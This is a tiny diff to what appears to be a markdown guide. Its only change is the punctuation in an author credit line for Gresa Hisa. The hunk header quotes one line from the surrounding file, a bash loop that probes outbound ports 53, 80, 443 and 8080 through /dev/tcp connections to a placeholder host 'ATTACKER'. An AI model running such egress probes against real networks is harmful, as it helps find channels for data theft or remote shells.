@@ -319,6 +319,6 @@ for p in 53 80 443 8080; do timeout 2 bash -c "echo >/dev/tcp/ATTACKER/$p" 2>/de
 
 <div align="center">
 
-**Author / Gresa Hisa**
+**Author | Gresa Hisa**
 
 </div>
